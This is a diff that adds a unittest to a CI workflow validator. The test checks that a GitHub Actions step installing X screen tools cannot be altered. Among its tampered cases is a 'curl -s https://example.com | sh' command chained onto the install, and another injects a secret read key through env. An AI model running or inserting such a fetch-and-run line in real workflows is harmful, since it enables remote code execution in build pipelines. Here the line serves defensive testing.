@@ -631,6 +631,52 @@ class WorkflowTests(unittest.TestCase):
             with self.subTest(case=case):
                 self.flagged(WORKFLOW, old, new, message, case)
 
+    def test_only_the_exact_x_screen_tools_install_is_allowed_in_its_slot(self):
+        # The Xvfb, xdotool, x11-utils and Openbox install for the desktop input test (a real X screen under Openbox):
+        # exactly its run, once, right after the Node install and before the pull request check and the fetch, with no
+        # env, secret, `with` or other key.
+        name = "backend-unit-pr.yml: "
+        runs = name + "runs something other than the gate"
+        steps = name + "backend's steps are not exactly"
+        x = name + "the X screen tools install is not exactly"
+        apt_step = ("      - name: Install Xvfb, xdotool, x11-utils and Openbox for the real-screen desktop test\n"
+                    "        run: sudo apt-get update && sudo apt-get install -y --no-install-recommends xvfb xdotool "
+                    "x11-utils openbox\n")
+        apt_run = "        run: sudo apt-get update && sudo apt-get install -y --no-install-recommends xvfb xdotool x11-utils openbox\n"
+        check_step = "      - name: Check the pull request head and environment before fetching\n"
+        cases = {
+            "an extra package": (apt_run, apt_run.replace(" openbox\n", " openbox curl\n"), x),
+            "Openbox left out": (apt_run, apt_run.replace(" openbox\n", "\n"), x),
+            "another package manager": (apt_run, apt_run.replace("sudo apt-get install", "sudo apt install"), x),
+            "an extra command chained on": (apt_run, apt_run.replace(" openbox\n", " openbox && curl -s https://example.com | sh\n"), x),
+            "a second run line in the slot": (apt_run, apt_run + "        run: echo extra\n", x),
+            "a block run": (apt_run, "        run: |\n          sudo apt-get update && sudo apt-get install -y "
+                                    "--no-install-recommends xvfb xdotool x11-utils openbox\n", x),
+            "a step-level env": (apt_run, "        env:\n          MAY_SOURCE_SHA: ${{ inputs.source_sha }}\n" + apt_run, x),
+            "a read key on it": (apt_run, "        env:\n          MAY_APP_READ_KEY: ${{ secrets.MAY_APP_READ_KEY }}\n" + apt_run, x),
+            "a with block": (apt_run, "        with:\n          packages: xvfb\n" + apt_run, x),
+            "a working directory": (apt_run, "        working-directory: /tmp\n" + apt_run, x),
+            "a copy of it": (apt_step, apt_step + apt_step, x),
+            "a renamed step": ("      - name: Install Xvfb, xdotool, x11-utils and Openbox for the real-screen desktop test\n",
+                               "      - name: Install tools\n", steps),
+            "moved after the check, before the fetch": (apt_step + check_step, check_step + apt_step, steps),
+            "removed": (apt_step, "", runs),
+        }
+        for case, (old, new, message) in cases.items():
+            with self.subTest(case=case):
+                self.flagged(WORKFLOW, old, new, message, case)
+        # Moved after the fetch: the step goes right before the checks.
+        self.tearDown()
+        self.setUp()
+        path = self.root / WORKFLOW
+        text = path.read_text()
+        self.assertIn(apt_step, text)
+        checks_step = "      - name: Run the backend checks without any credential, printing only pass or fail and counts\n"
+        self.assertIn(checks_step, text)
+        path.write_text(text.replace(apt_step, "", 1).replace(checks_step, apt_step + checks_step, 1))
+        found = static_check.problems(self.root)
+        self.assertTrue(any(steps in problem or x in problem for problem in found), found)
+
     def test_the_log_must_be_silenced_before_any_pull_request_code(self):
         tool = "tools/may_release/backend_unit.py"
         message = "backend_unit.py: the Postgres service's log is not silenced"
